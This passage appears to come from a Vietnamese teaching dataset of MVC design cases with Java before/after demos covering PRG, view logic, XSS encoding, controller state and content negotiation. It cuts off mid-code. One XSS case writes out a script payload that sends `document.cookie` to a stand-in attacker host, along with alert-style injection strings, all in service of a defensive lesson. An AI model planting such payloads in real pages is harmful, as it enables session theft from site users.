+    groupName: "Luồng Điều hướng, Ranh giới Trình bày, Bảo mật Đầu ra và Quản lý Trạng thái"
+    cases:
+      - index: 0
+        situation: "Một ứng dụng web dùng POST tạo đơn rồi trả trực tiếp HTML xác nhận; khi khách làm mới trình duyệt sau thanh toán, cùng đơn hàng được tạo thêm một lần. Nhóm cần đánh giá cách xử lý điều hướng sau thao tác thay đổi trạng thái và dấu hiệu đơn đã được xử lý."
+        resolve: "Áp dụng mẫu Post/Redirect/Get (PRG): sau khi xử lý POST tạo đơn thành công, Controller trả về HTTP redirect (302/303) trỏ tới endpoint GET hiển thị trang xác nhận kèm mã đơn hàng, thay vì render HTML trực tiếp trong phản hồi POST. Kết hợp thêm khóa idempotency hoặc mã phiên giao dịch một lần gắn vào form để chặn gửi trùng nếu người dùng nhấn nút gửi nhiều lần hoặc quay lại bằng nút Back."
+        knowledge: "Khi trình duyệt làm mới (F5) một trang được render trực tiếp từ phản hồi POST, trình duyệt sẽ gửi lại đúng request POST đó và kích hoạt lại thao tác thay đổi trạng thái. Mẫu Post/Redirect/Get tách biệt request ghi (POST) khỏi request đọc kết quả (GET), đảm bảo thao tác làm mới trang chỉ tải lại trang xem thông tin an toàn."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller trả thẳng `200 OK + HTML` ngay trong phản hồi `POST /orders`. Trên trình duyệt, URL thanh địa chỉ vẫn là `/orders` của request `POST`; khi người dùng nhấn F5/Reload, trình duyệt gửi lại y nguyên `POST /orders` và tạo đơn hàng thứ hai.
+          - **Kịch bản lỗi thực tế:** Khách đặt 1 đơn hàng (`sku = LAPTOP, qty = 1`) -> nhận trang xác nhận -> bấm F5 để xem lại mã vận đơn -> hệ thống ghi nhận 2 đơn hàng giống hệt nhau trong database.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+          import java.util.concurrent.atomic.AtomicInteger;
+
+          public class MvcPostRedirectGetIdempotencyDemo {
+
+              record HttpResponse(int status, String location, String body) {}
+              record OrderRecord(String orderId, String item) {}
+
+              // ===== BEFORE: POST tra HTML truc tiep -> Browser Refresh gui lai POST =====
+              static class LegacyOrderController {
+                  final List<OrderRecord> db = new ArrayList<>();
+                  final AtomicInteger seq = new AtomicInteger(1);
+
+                  HttpResponse postCreateOrder(String item) {
+                      String id = "ORD-" + seq.getAndIncrement();
+                      db.add(new OrderRecord(id, item));
+                      return new HttpResponse(200, null, "<html>Order confirmed: " + id + "</html>");
+                  }
+              }
+
+              // ===== AFTER: PRG (303 Redirect -> GET) + Idempotency Token =====
+              static class CleanPrgOrderController {
+                  final Map<String, OrderRecord> ordersById = new LinkedHashMap<>();
+                  final Map<String, String> idempotencyTokens = new HashMap<>();
+                  final AtomicInteger seq = new AtomicInteger(1);
+
+                  HttpResponse postCreateOrder(String item, String submissionToken) {
+                      // Chan double-submit hoac bam Back submit lai cung token
+                      String existingOrderId = idempotencyTokens.get(submissionToken);
+                      if (existingOrderId != null) {
+                          return new HttpResponse(303, "/orders/" + existingOrderId, "");
+                      }
+                      String id = "ORD-" + seq.getAndIncrement();
+                      ordersById.put(id, new OrderRecord(id, item));
+                      idempotencyTokens.put(submissionToken, id);
+                      // 303 See Other buoc trinh duyet chuyen sang GET trang xac nhan
+                      return new HttpResponse(303, "/orders/" + id, "");
+                  }
+
+                  HttpResponse getConfirmation(String orderId) {
+                      OrderRecord record = ordersById.get(orderId);
+                      if (record == null) return new HttpResponse(404, null, "Not found");
+                      return new HttpResponse(200, null, "<html>Confirmed: " + record.orderId() + " (" + record.item() + ")</html>");
+                  }
+              }
+
+              public static void main(String[] args) {
+                  // Mo phong Before: F5 tren trang ket qua POST lam trinh duyet gui lai POST
+                  LegacyOrderController before = new LegacyOrderController();
+                  HttpResponse firstPost = before.postCreateOrder("LAPTOP");
+                  HttpResponse browserF5Before = before.postCreateOrder("LAPTOP"); // F5 repeats POST
+                  if (before.db.size() != 2 || firstPost.status() != 200 || browserF5Before.status() != 200) {
+                      throw new AssertionError("Before should create duplicate order on refresh");
+                  }
+
+                  // Mo phong After: POST tra 303 -> trinh duyet goi GET; F5 chi lap lai GET!
+                  CleanPrgOrderController after = new CleanPrgOrderController();
+                  HttpResponse postRes = after.postCreateOrder("LAPTOP", "TOKEN-XYZ");
+                  if (postRes.status() != 303 || !"/orders/ORD-1".equals(postRes.location())) {
+                      throw new AssertionError("Expected 303 redirect, got: " + postRes);
+                  }
+                  String orderId = postRes.location().substring("/orders/".length());
+                  HttpResponse get1 = after.getConfirmation(orderId);
+                  HttpResponse f5Refresh = after.getConfirmation(orderId); // F5 chi goi GET
+                  HttpResponse doubleSubmit = after.postCreateOrder("LAPTOP", "TOKEN-XYZ"); // Back + submit lai
+
+                  if (after.ordersById.size() != 1 || !get1.body().equals(f5Refresh.body())
+                          || !postRes.location().equals(doubleSubmit.location())) {
+                      throw new AssertionError("PRG + Idempotency failed: count=" + after.ordersById.size());
+                  }
+                  System.out.println("Before orders=" + before.db.size()
+                          + " | After orders=" + after.ordersById.size() + " (303 PRG + Idempotency PASS)");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcPostRedirectGetIdempotencyDemo.java && java MvcPostRedirectGetIdempotencyDemo
+            ```
+          - **Case biên tự thử:**
+            1. Gửi `postCreateOrder("LAPTOP", "TOKEN-NEW")` với một token mới hoàn toàn để kiểm tra đơn thứ hai (`ORD-2`) được tạo hợp lệ.
+            2. Gửi `getConfirmation("ORD-999")` để xác minh endpoint GET xử lý an toàn mã đơn không tồn tại với `404`.
+        readmeRelated:
+          anchorList: []
+      - index: 1
+        situation: "Một hệ thống quản lý sinh viên hiển thị danh sách từ Model nhưng template tự tính học phí theo loại sinh viên bằng nhiều câu điều kiện; khi quy tắc học phí thay đổi, màn hình in hóa đơn và trang web cho số tiền khác nhau. Đội kiến trúc cần đánh giá ranh giới giữa trình bày và quyết định nghiệp vụ."
+        resolve: "Chuyển toàn bộ công thức và điều kiện tính học phí vào tầng Model/Domain Service để tính toán một lần thống nhất, sau đó gán sẵn giá trị học phí đã tính vào ViewModel/DTO truyền cho cả template trang web và mẫu in hóa đơn. Template View chỉ thực hiện trình bày, định dạng số tiền hoặc bố cục đơn thuần, loại bỏ hoàn toàn các nhánh rẽ tính toán nghiệp vụ trong giao diện."
+        knowledge: "View trong MVC phải tuân thủ nguyên tắc trình bày thụ động ở mức nghiệp vụ: chỉ đọc dữ liệu đã chuẩn bị từ Model và áp dụng logic hiển thị thuần túy. Đưa quy tắc tính toán vào template gây trùng lặp logic giữa các đầu ra (web, hóa đơn in, email), khó kiểm thử đơn vị và dễ dẫn tới sai lệch số liệu khi bảo trì."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Quy tắc tính học phí (giảm 50% cho sinh viên học bổng, cộng phụ phí thực hành) bị viết rải rác trong hai template View (`web-tuition.html` và `invoice-print.html`) bằng câu điều kiện của template engine thay vì tính một lần trong Model.
+          - **Input gây sai lệch:** Sinh viên loại `SCHOLARSHIP`, đăng ký `20` tín chỉ -> quy tắc mới tăng mức giảm lên 60% được sửa ở `web-tuition.html` (`8_000_000`) nhưng quên sửa `invoice-print.html` (`10_000_000`), dẫn đến web báo một số tiền còn hóa đơn in ra số khác.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+          import java.math.RoundingMode;
+
+          public class MvcPassiveViewBusinessRuleDemo {
+
+              enum StudentType { REGULAR, SCHOLARSHIP }
+              record StudentInput(String id, String name, StudentType type, int credits) {}
+
+              // ===== BEFORE: Moi View tu tinh hoc phi bang if/else -> lech so giua 2 man hinh =====
+              static String legacyWebTemplate(StudentInput s) {
+                  BigDecimal base = BigDecimal.valueOf(s.credits()).multiply(new BigDecimal("1000000"));
+                  // Sua giam 60% cho hoc bong
+                  BigDecimal due = (s.type() == StudentType.SCHOLARSHIP)
+                          ? base.multiply(new BigDecimal("0.40")) : base;
+                  return "WEB|" + s.name() + "|tuition=" + due.setScale(0, RoundingMode.HALF_UP);
+              }
+
+              static String legacyPrintInvoiceTemplate(StudentInput s) {
+                  BigDecimal base = BigDecimal.valueOf(s.credits()).multiply(new BigDecimal("1000000"));
+                  // Quen cap nhat: van giam 50% cu!
+                  BigDecimal due = (s.type() == StudentType.SCHOLARSHIP)
+                          ? base.multiply(new BigDecimal("0.50")) : base;
+                  return "PRINT|" + s.name() + "|tuition=" + due.setScale(0, RoundingMode.HALF_UP);
+              }
+
+              // ===== AFTER: Model/Domain tinh 1 lan; cac View chi trinh bay gia tri co san =====
+              record TuitionViewModel(String studentName, String badgeLabel, BigDecimal tuitionAmount) {}
+
+              static final class TuitionCalculatorService {
+                  private static final BigDecimal CREDIT_PRICE = new BigDecimal("1000000");
+
+                  TuitionViewModel prepareViewModel(StudentInput s) {
+                      BigDecimal base = BigDecimal.valueOf(s.credits()).multiply(CREDIT_PRICE);
+                      BigDecimal discountRate = (s.type() == StudentType.SCHOLARSHIP)
+                              ? new BigDecimal("0.60") : BigDecimal.ZERO;
+                      BigDecimal finalAmount = base.multiply(BigDecimal.ONE.subtract(discountRate))
+                              .setScale(0, RoundingMode.HALF_UP);
+                      String badge = (s.type() == StudentType.SCHOLARSHIP) ? "HOC BONG" : "CHINH QUY";
+                      return new TuitionViewModel(s.name(), badge, finalAmount);
+                  }
+              }
+
+              static String cleanWebView(TuitionViewModel vm) {
+                  return "WEB|" + vm.studentName() + " [" + vm.badgeLabel() + "]|tuition=" + vm.tuitionAmount();
+              }
+
+              static String cleanPrintInvoiceView(TuitionViewModel vm) {
+                  return "PRINT|" + vm.studentName() + "|tuition=" + vm.tuitionAmount();
+              }
+
+              public static void main(String[] args) {
+                  StudentInput student = new StudentInput("SV01", "Minh", StudentType.SCHOLARSHIP, 20);
+
+                  String badWeb = legacyWebTemplate(student);
+                  String badPrint = legacyPrintInvoiceTemplate(student);
+                  if (badWeb.contains("8000000") && badPrint.contains("10000000")) {
+                      System.out.println("Before diverged: " + badWeb + " vs " + badPrint);
+                  }
+
+                  TuitionViewModel vm = new TuitionCalculatorService().prepareViewModel(student);
+                  String goodWeb = cleanWebView(vm);
+                  String goodPrint = cleanPrintInvoiceView(vm);
+                  if (!goodWeb.endsWith("tuition=8000000") || !goodPrint.endsWith("tuition=8000000")) {
+                      throw new AssertionError("Views must render identical calculated tuition: " + goodWeb + " / " + goodPrint);
+                  }
+                  System.out.println("After PASS: Web and Print render identical tuition from Model.");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcPassiveViewBusinessRuleDemo.java && java MvcPassiveViewBusinessRuleDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thêm một đầu ra thứ ba (ví dụ `cleanEmailNotificationView(vm)`) dùng chung `TuitionViewModel` để kiểm chứng nguyên lý không trùng lặp công thức.
+            2. Thử `StudentType.REGULAR` với `credits = 0` và bổ sung invariant kiểm tra `credits > 0` vào `TuitionCalculatorService`.
+        readmeRelated:
+          anchorList: []
+      - index: 2
+        situation: "Một trang quản trị hiển thị thông báo do người dùng gửi, template chèn trực tiếp nội dung vào HTML như markup; một nội dung nhập có đoạn script khiến trình duyệt người xem thực thi mã không mong muốn. Người học cần xác định trách nhiệm mã hóa đầu ra của View và yêu cầu kiểm soát dữ liệu nhập trong luồng MVC."
+        resolve: "Thay thế cơ chế chèn HTML thô (như th:utext hay unescaped output) bằng cơ chế tự động mã hóa ngữ cảnh HTML mặc định của template engine để biến thẻ script thành văn bản vô hại. Nếu nghiệp vụ thực sự yêu cầu người dùng soạn nội dung định dạng phong phú, phải lọc sạch (sanitize) HTML theo danh sách thẻ/thuộc tính an toàn trước khi lưu hoặc hiển thị, đồng thời kiểm tra độ dài/ký tự hợp lệ ở Controller và kết hợp Content Security Policy (CSP)."
+        knowledge: "Lỗ hổng Stored Cross-Site Scripting (XSS) phát sinh khi dữ liệu không đáng tin cậy được đưa thẳng vào DOM mà không qua Output Encoding phù hợp với ngữ cảnh (HTML body, thuộc tính, URL, JavaScript). Trong MVC, View chịu trách nhiệm cuối cùng về mã hóa đầu ra theo ngữ cảnh hiển thị, còn Controller/Model chịu trách nhiệm xác thực và chuẩn hóa dữ liệu đầu vào."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Template View dùng chế độ render HTML thô (`unescaped` như `th:utext` hay `<%= ... %>` không escape) đối với nội dung thông báo do người dùng nhập. Model và Controller cũng không giới hạn hoặc lọc bỏ markup nguy hiểm.
+          - **Input tấn công:** Người dùng gửi nội dung `"Xin chao <script>fetch('https://evil.example?c='+document.cookie)</script>"` -> khi quản trị viên mở trang admin, trình duyệt biên dịch thẻ `<script>` thành mã JavaScript thực thi trực tiếp (Stored XSS).
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          public class MvcViewOutputEncodingXssDemo {
+
+              // ===== BEFORE: View chen truc tiep raw HTML khong escape =====
+              static String unsafeRenderAnnouncement(String userMessage) {
+                  return "<div class=\"notice\">" + userMessage + "</div>";
+              }
+
+              // ===== AFTER: Controller kiem soat dau vao + View thuc hien Context-Aware HTML Encoding =====
+              static String validateAnnouncementInput(String rawInput) {
+                  if (rawInput == null || rawInput.isBlank() || rawInput.length() > 500) {
+                      throw new IllegalArgumentException("Invalid announcement length");
+                  }
+                  return rawInput.trim();
+              }
+
+              static String escapeHtmlBody(String text) {
+                  StringBuilder out = new StringBuilder(text.length() + 16);
+                  for (int i = 0; i < text.length(); i++) {
+                      char c = text.charAt(i);
+                      switch (c) {
+                          case '&' -> out.append("&amp;");
+                          case '<' -> out.append("&lt;");
+                          case '>' -> out.append("&gt;");
+                          case '"' -> out.append("&quot;");
+                          case '\'' -> out.append("&#x27;");
+                          default -> out.append(c);
+                      }
+                  }
+                  return out.toString();
+              }
+
+              static String safeRenderAnnouncement(String validatedMessage) {
+                  return "<div class=\"notice\">" + escapeHtmlBody(validatedMessage) + "</div>";
+              }
+
+              public static void main(String[] args) {
+                  String xssPayload = "Xin chao <script>alert('XSS')</script>";
+
+                  String vulnerableHtml = unsafeRenderAnnouncement(xssPayload);
+                  if (!vulnerableHtml.contains("<script>")) {
+                      throw new AssertionError("Before must expose raw script tag");
+                  }
+
+                  String validated = validateAnnouncementInput(xssPayload);
+                  String safeHtml = safeRenderAnnouncement(validated);
+                  if (safeHtml.contains("<script>") || !safeHtml.contains("&lt;script&gt;")) {
+                      throw new AssertionError("Output encoding failed: " + safeHtml);
+                  }
+                  System.out.println("Before=" + vulnerableHtml);
+                  System.out.println("After =" + safeHtml + " (XSS neutralized by View encoding)");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcViewOutputEncodingXssDemo.java && java MvcViewOutputEncodingXssDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử payload nằm trong thuộc tính HTML (`" onmouseover="alert(1)`) để thấy ký tự `"` và `'` bắt buộc phải được escape sang `&quot;` và `&#x27;`.
+            2. Thử chuỗi toàn khoảng trắng hoặc vượt quá `500` ký tự để xác minh tầng Controller/Model chặn trước khi lưu.
+        readmeRelated:
+          anchorList: []
+      - index: 3
+        situation: "Một Controller dùng biến instance để lưu giỏ hàng của request gần nhất nhằm tránh truy vấn lại Model; khi nhiều khách truy cập đồng thời, giỏ hàng của người này xuất hiện trên trang người khác. Nhóm cần phân tích vòng đời Controller trong Spring MVC và cách quản lý trạng thái theo từng request hoặc phiên."
+        resolve: "Loại bỏ hoàn toàn biến instance có khả năng thay đổi trạng thái (mutable state) khỏi lớp Controller. Chuyển dữ liệu giỏ hàng sang lưu trữ theo định danh phiên hoặc tài khoản người dùng (HTTP Session, session-scoped bean được quản lý an toàn hoặc cơ sở dữ liệu/cache gắn với userId/cartId) và truyền dữ liệu qua biến cục bộ hoặc đối tượng Model của từng request."
+        knowledge: "Trong Spring MVC, các bean Controller mặc định có vòng đời singleton — chỉ một thể hiện duy nhất được dùng chung cho mọi luồng xử lý request đồng thời. Lưu trạng thái người dùng trên trường instance của singleton bean phá vỡ tính an toàn luồng (thread safety) và gây rò rỉ dữ liệu chéo giữa các phiên; trạng thái chỉ được tồn tại ở phạm vi cục bộ request, session hoặc kho lưu trữ bền vững."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Controller được khởi tạo dưới dạng **Singleton bean** dùng chung cho mọi request thread đồng thời, nhưng lại giữ trường mutable `private List<String> currentCart` trên thân class Controller.
+          - **Kịch bản lỗi đồng thời:** Thread A của User `alice` gọi `viewCart("alice")` gán `currentCart = ["Laptop"]`; ngay trước khi View của Alice render, Thread B của User `bob` chạy `viewCart("bob")` ghi đè `currentCart = ["Milk"]` -> Alice nhìn thấy giỏ hàng `"Milk"` của Bob!
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+          import java.util.concurrent.*;
+
+          public class MvcStatelessSingletonControllerDemo {
+
+              // ===== BEFORE: Singleton Controller giu mutable instance field =====
+              static class StatefulLeakyController {
+                  private List<String> lastCart; // NGUY HIEM: dung chung giua moi thread!
+                  private final Map<String, List<String>> store;
+
+                  StatefulLeakyController(Map<String, List<String>> store) { this.store = store; }
+
+                  String handleViewCart(String userId) {
+                      this.lastCart = store.get(userId);
+                      try { Thread.sleep(20); } catch (InterruptedException ignored) {}
+                      return userId + "->" + this.lastCart;
+                  }
+              }
+
+              // ===== AFTER: Singleton Controller stateless, trang thai nam o Session/Store theo userId & bien cuc bo =====
+              static class StatelessCleanController {
+                  private final Map<String, List<String>> store; // chi giu dependency stateless/thread-safe
+
+                  StatelessCleanController(Map<String, List<String>> store) { this.store = store; }
+
+                  String handleViewCart(String sessionUserId) {
+                      // Chi dung bien cuc bo (stack-confined) trong tung request thread
+                      List<String> userCartModel = List.copyOf(store.getOrDefault(sessionUserId, List.of()));
+                      try { Thread.sleep(20); } catch (InterruptedException ignored) {}
+                      return sessionUserId + "->" + userCartModel;
+                  }
+              }
+
+              public static void main(String[] args) throws Exception {
+                  Map<String, List<String>> sessionCarts = new ConcurrentHashMap<>();
+                  sessionCarts.put("alice", List.of("Laptop"));
+                  sessionCarts.put("bob", List.of("Milk"));
+
+                  ExecutorService pool = Executors.newFixedThreadPool(2);
+                  try {
+                      // Before: chay song song 2 request cung luc tren 1 singleton controller
+                      StatefulLeakyController leaky = new StatefulLeakyController(sessionCarts);
+                      Future<String> a1 = pool.submit(() -> leaky.handleViewCart("alice"));
+                      Thread.sleep(5);
+                      Future<String> b1 = pool.submit(() -> leaky.handleViewCart("bob"));
+                      System.out.println("Before concurrent output: " + a1.get() + " | " + b1.get());
+
+                      // After: chay 50 luot song song, khong bao gio ro ri gio hang cheo
+                      StatelessCleanController clean = new StatelessCleanController(sessionCarts);
+                      for (int i = 0; i < 20; i++) {
+                          Future<String> fa = pool.submit(() -> clean.handleViewCart("alice"));
+                          Future<String> fb = pool.submit(() -> clean.handleViewCart("bob"));
+                          if (!"alice->[Laptop]".equals(fa.get()) || !"bob->[Milk]".equals(fb.get())) {
+                              throw new AssertionError("Cross-user cart leak detected!");
+                          }
+                      }
+                      System.out.println("After PASS: 0 cross-session leaks across concurrent requests.");
+                  } finally {
+                      pool.shutdownNow();
+                  }
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcStatelessSingletonControllerDemo.java && java MvcStatelessSingletonControllerDemo
+            ```
+          - **Case biên tự thử:**
+            1. Nếu dùng `SimpleDateFormat` (không thread-safe) làm biến instance trong Controller để format ngày, nó cũng gây lỗi tương tự -> hãy thay bằng `DateTimeFormatter` bất biến hoặc biến cục bộ.
+            2. Khi cần lưu giỏ hàng cho khách chưa đăng nhập, gắn giỏ hàng với một `cartSessionId` ngẫu nhiên lưu trong DB/Redis thay vì trường trên Controller.
+        readmeRelated:
+          anchorList: []
+      - index: 4
+        situation: "Một trang quản lý hồ sơ dùng session lưu một bản nháp form rồi người dùng mở hai tab để sửa hai hồ sơ khác nhau; mỗi lần chuyển tab, dữ liệu nháp trong View bị ghi đè và có lúc lưu sai hồ sơ. Đội kỹ thuật cần xem xét ranh giới trạng thái của Model, session và định danh biểu mẫu giữa các request."
+        resolve: "Không dùng một khóa session duy nhất dùng chung cho mọi thao tác chỉnh sửa hồ sơ. Thay vào đó, gắn định danh hồ sơ (profileId) và/hoặc mã phiên làm việc riêng cho từng cửa sổ/biểu mẫu (draftId truyền qua URL hoặc hidden field của View) để lưu tách biệt từng bản nháp nếu thực sự cần lưu nháp phía server, hoặc giữ trạng thái form theo từng request (stateless theo ID tài nguyên kèm version kiểm tra xung đột) để mỗi tab độc lập hoàn toàn."
+        knowledge: "HTTP Session được trình duyệt chia sẻ giữa mọi tab trong cùng phiên đăng nhập, nên không phù hợp để lưu trạng thái đơn lẻ của một luồng hội thoại đa cửa sổ nếu không gắn khóa định danh theo cuộc hội thoại/tài nguyên. Phân định rõ trạng thái cấp phiên (đăng nhập) với trạng thái cấp request hoặc theo từng form đang mở giúp tránh điều kiện tranh chấp và ghi đè nhầm dữ liệu."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Trình duyệt dùng chung 1 `JSESSIONID` cookie cho tất cả các tab. Controller lại lưu bản nháp vào đúng một key cứng `"CURRENT_PROFILE_DRAFT"` trong HTTP Session.
+          - **Kịch bản lỗi hai tab:** Tab 1 mở `profileId = 10` (lưu `draft` vào key chung); người dùng mở Tab 2 sửa `profileId = 20` (ghi đè cùng key `"CURRENT_PROFILE_DRAFT"` bằng dữ liệu của hồ sơ 20); người dùng quay lại Tab 1 bấm Lưu -> Controller lấy nhầm bản nháp của hồ sơ 20 ghi vào hồ sơ 10!
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.util.*;
+
+          public class MvcMultiTabDraftIsolationDemo {
+
+              record ProfileDraft(String profileId, String displayName, long version) {}
+
+              // ===== BEFORE: 1 key session dung chung cho moi tab =====
+              static class LegacySessionDraftController {
+                  private final Map<String, Object> httpSession = new HashMap<>();
+
+                  void openTab(String profileId, String name) {
+                      httpSession.put("CURRENT_DRAFT", new ProfileDraft(profileId, name, 1));
+                  }
+
+                  ProfileDraft submitTab(String ignoredUrlId) {
+                      return (ProfileDraft) httpSession.get("CURRENT_DRAFT"); // Lay nham tab khac!
+                  }
+              }
+
+              // ===== AFTER: Tach khoa theo (profileId + windowDraftId) va kiem tra khop ID =====
+              static class CleanMultiTabController {
+                  private final Map<String, ProfileDraft> draftsByScopedKey = new HashMap<>();
+
+                  String openEditForm(String profileId, String currentName, long version) {
+                      String draftId = UUID.randomUUID().toString(); // Moi tab co draftId rieng tren hidden field/URL
+                      String key = scopedKey(profileId, draftId);
+                      draftsByScopedKey.put(key, new ProfileDraft(profileId, currentName, version));
+                      return draftId;
+                  }
+
+                  void updateDraft(String profileId, String draftId, String editedName) {
+                      String key = scopedKey(profileId, draftId);
+                      ProfileDraft existing = draftsByScopedKey.get(key);
+                      if (existing == null || !existing.profileId().equals(profileId)) {
+                          throw new IllegalStateException("Draft not found for profile " + profileId);
+                      }
+                      draftsByScopedKey.put(key, new ProfileDraft(profileId, editedName, existing.version()));
+                  }
+
+                  ProfileDraft submit(String urlProfileId, String hiddenDraftId) {
+                      String key = scopedKey(urlProfileId, hiddenDraftId);
+                      ProfileDraft draft = draftsByScopedKey.remove(key);
+                      if (draft == null || !draft.profileId().equals(urlProfileId)) {
+                          throw new IllegalArgumentException("Cross-tab mismatch or expired draft");
+                      }
+                      return draft;
+                  }
+
+                  private static String scopedKey(String profileId, String draftId) {
+                      return profileId + "::" + draftId;
+                  }
+              }
+
+              public static void main(String[] args) {
+                  // Before: Tab 2 ghi de du lieu cua Tab 1
+                  LegacySessionDraftController before = new LegacySessionDraftController();
+                  before.openTab("P-10", "Alice");
+                  before.openTab("P-20", "Bob"); // Mo tab thu 2
+                  ProfileDraft savedFromTab1Before = before.submitTab("P-10");
+                  if (!"P-20".equals(savedFromTab1Before.profileId())) {
+                      throw new AssertionError("Before should demonstrate tab overwrite");
+                  }
+
+                  // After: Moi tab giu draftId rieng -> khong bao gio ghi de cheo
+                  CleanMultiTabController after = new CleanMultiTabController();
+                  String tab1Draft = after.openEditForm("P-10", "Alice", 1L);
+                  String tab2Draft = after.openEditForm("P-20", "Bob", 1L);
+                  after.updateDraft("P-10", tab1Draft, "Alice Updated");
+                  after.updateDraft("P-20", tab2Draft, "Bob Updated");
+
+                  ProfileDraft res1 = after.submit("P-10", tab1Draft);
+                  ProfileDraft res2 = after.submit("P-20", tab2Draft);
+                  if (!"P-10".equals(res1.profileId()) || !"Alice Updated".equals(res1.displayName())
+                          || !"P-20".equals(res2.profileId()) || !"Bob Updated".equals(res2.displayName())) {
+                      throw new AssertionError("Tab drafts leaked or overwritten!");
+                  }
+                  System.out.println("Before Tab1 saved=" + savedFromTab1Before.profileId()
+                          + " | After Tab1=" + res1.profileId() + ", Tab2=" + res2.profileId() + " (Isolated PASS)");
+              }
+          }
+          ```
+
+          **3. Cách kiểm chứng & thực hành mở rộng:**
+          - Chạy kiểm chứng:
+            ```bash
+            javac MvcMultiTabDraftIsolationDemo.java && java MvcMultiTabDraftIsolationDemo
+            ```
+          - **Case biên tự thử:**
+            1. Thử truyền nhầm `tab2Draft` vào URL `P-10` (`after.submit("P-10", tab2Draft)`) để xác nhận server từ chối ngay lỗi đối chiếu `profileId::draftId`.
+            2. Mở hai tab sửa **cùng một hồ sơ `P-10`** -> bổ sung kiểm tra `version` (optimistic locking) để tab lưu sau phát hiện dữ liệu đã thay đổi thay vì ghi đè thầm lặng.
+        readmeRelated:
+          anchorList: []
+  - groupID: 3
+    groupName: "Hợp đồng Kênh Giao tiếp, Hiệu năng Dữ liệu, Bảo mật và Redirect"
+    cases:
+      - index: 0
+        situation: "Một API đặt hàng và một trang HTML cùng sử dụng controller duy nhất; code luôn trả tên template View ngay cả khi client gửi Accept: application/json, làm ứng dụng mobile nhận nội dung HTML không đọc được. Người học cần phân tích cách chọn kiểu response và hợp đồng khác nhau của các kênh giao tiếp ở tầng Controller."
+        resolve: "Tách riêng phương thức hoặc lớp Controller chuyên biệt cho kênh HTML (@Controller trả về tên View/redirect) và kênh REST JSON API (@RestController hoặc @ResponseBody trả DTO với HTTP status code tường minh), hoặc cấu hình content negotiation dựa trên header Accept/produces nếu buộc phải dùng chung đường dẫn. Việc tách ranh giới kênh giúp định nghĩa rõ hợp đồng payload, mã lỗi JSON và luồng điều hướng HTML riêng biệt cho từng loại client."
+        knowledge: "Kênh web server-rendered (View HTML, redirect, thông báo flash) và kênh API dữ liệu (JSON/XML, status code chuẩn REST, cấu trúc lỗi thống nhất) có vòng đời tương tác và hợp đồng phản hồi khác nhau. Tầng Controller có nhiệm vụ điều phối đúng định dạng biểu diễn thông qua Content Negotiation hoặc phân tách bộ điều khiển theo kênh giao tiếp mà không lặp lại logic nghiệp vụ ở tầng Model."
+        answer: |
+          **1. Phân tích lỗi / Phản ví dụ:**
+          - **Nguyên nhân:** Chỉ có một Controller duy nhất trả cứng tên View HTML (`"order/detail"`) mà bỏ qua `Accept` header cũng như hợp đồng riêng của REST API (cần JSON DTO, `Content-Type: application/json` và HTTP status code rõ ràng thay vì redirect/HTML).
+          - **Input gây hỏng client:** Ứng dụng mobile gửi `GET /orders/42` với header `Accept: application/json` -> server lại trả `Content-Type: text/html` kèm chuỗi `<html>...</html>`, khiến JSON parser trên mobile crash ngay lập tức.
+
+          **2. Hiện vật thực hành hoàn chỉnh (Java Before -> After):**
+          ```java
+          import java.math.BigDecimal;
+
+          public class MvcChannelNegotiationControllerDemo {
+
+              record OrderDetails(String id, BigDecimal total, String status) {}
+              record HttpResponse(int status, String contentType, String body) {}
+
+              // Lõi Model dùng chung hoàn toàn giữa Web HTML và REST JSON
+              static class OrderQueryService {
+                  OrderDetails getOrder(String id) {
+                      return new OrderDetails(id, new BigDecimal("250.00"), "PAID");
+                  }
+              }
+
+              // ===== BEFORE: 1 Controller luon tra HTML view bat chap Accept header =====
+              static class LegacyController {
+                  private final OrderQueryService service;
+                  LegacyController(OrderQueryService service) { this.service = service; }
+
+                  HttpResponse getOrder(String id, String acceptHeader) {
+                      OrderDetails d = service.getOrder(id);
+                      return new HttpResponse(200, "text/html", "<html><body>Order " + d.id() + "</body></html>");
+                  }
+              }
+
+              // ===== AFTER: Tach WebHtmlController va RestJsonController (hoac Dispatcher theo Accept) dung chung Service =====
+              static class WebOrderController {
+                  private final OrderQueryService service;
+                  WebOrderController(OrderQueryService service) { this.service = service; }
+
+                  HttpResponse viewOrderPage(String id) {
+                      OrderDetails d = service.getOrder(id);
+                      return new HttpResponse(200, "text/html",
+                              "<html><body>Order " + d.id() + " - " + d.status() + "</body></html>");
+                  }
+              }
+
+              static class ApiOrderRestController {
+                  private final OrderQueryService service;
+                  ApiOrderRestController(OrderQueryService service) { this.service = service; }
+
+                  HttpResponse getOrderJson(String id) {
+                      OrderDetails d = service.getOrder(id);
+                      String json = "{\"id\":\"" + d.id() + "\",\"total\":" + d.total()
+                              + ",\"status\":\"" + d.status() + "\"}";
+                      return new HttpResponse(200, "application/json", json);
+                  }
+              }
+
+              static class ChannelRouter {
+                  private final WebOrderController webCtrl;
+                  private final ApiOrderRestController apiCtrl;
+
